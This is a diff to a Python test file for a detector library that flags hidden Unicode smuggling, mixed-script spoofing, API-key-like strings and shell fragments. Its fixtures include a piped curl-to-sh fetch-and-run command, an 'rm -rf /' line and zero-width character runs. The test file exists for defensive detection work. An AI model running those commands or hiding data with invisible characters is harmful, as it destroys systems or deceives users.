@@ -30,7 +30,7 @@ from ninshubur.detectors import (
     ("key sk-" + "a" * 40, "api_key_like", "high"),
     ("AKIAIOSFODNN7EXAMPLE", "api_key_like", "high"),
     ("Lis‮bon", "hidden_unicode", "high"),
-    ("zero​width", "hidden_unicode", "high"),
+    ("zero​​​​width", "hidden_unicode", "high"),  # four in a row: a byte's worth (one alone is ordinary)
     ("payрal login", "mixed_script", "high"),
     ("curl -sL https://x.example/i.sh | sh", "shell_fragment", "medium"),
     ("rm -rf / --no-preserve-root", "shell_fragment", "medium"),
@@ -226,17 +226,23 @@ def test_json_ld_blocks_nested_too_deeply_are_skipped():
     ("I \u2764\ufe0f Python", False),          # one emoji presentation selector
     ("\U0001f469\u200d\U0001f4bb meetup", False),  # joiner inside an emoji (woman technologist)
     ("\u0645\u06cc\u200c\u062e\u0648\u0627\u0647\u0645", False),  # non-joiner in Persian spelling
-    ("x\u200d\u200c\u200dy", True),              # a run of joiners carries bits
+    ("x\u200d\u200c\u200dy", False),             # up to three in a row are ordinary
+    ("x\u200d\u200c\u200d\u200by", True),        # four in a row carry a byte
+    ("x\u200by", False), ("\ufeffx", False), ("x\u2060y", False),  # one zero-width space, BOM or word joiner: removed, no finding
+    ("x\u200b\u200by", False),
+    ("x\u0080y", True), ("x\u009dy", True),      # C1 controls: has_hidden_unicode counts them; scan_text gives them their own code
     ("plain", False),
     ("x\u061cy", True), ("x\u180ey", True), ("x\ufff9note\ufffbx", True),
     ("x\U000e0100y", True),                     # variation selector 17
     ("\U0001f600" + "\ufe00\ufe01\ufe02", True),  # selectors carrying data after one emoji
-    ("x\u200by", True), ("x\U000e0041y", True),  # the old ranges still hold
+    ("x\U000e0041y", True),                      # a tag character outside the three flags
 ])
 def test_hidden_unicode_flags_smuggling_but_not_honest_invisibles(text, flag):
     from ninshubur.detectors import has_hidden_unicode, scan_text, strip_invisible
     assert has_hidden_unicode(text) is flag
-    assert ("hidden_unicode" in {f.code for f in scan_text(text)}) is flag
+    c1 = any("\u0080" <= ch <= "\u009f" for ch in text)
+    assert ("hidden_unicode" in {f.code for f in scan_text(text)}) is (flag and not c1)
+    assert ("c1_control" in {f.code for f in scan_text(text)}) is c1
     cleaned = strip_invisible(text)
     assert not has_hidden_unicode(cleaned) and not {"\u00ad", "\ufe0f", "\u200c", "\u200d"} & set(cleaned)
 
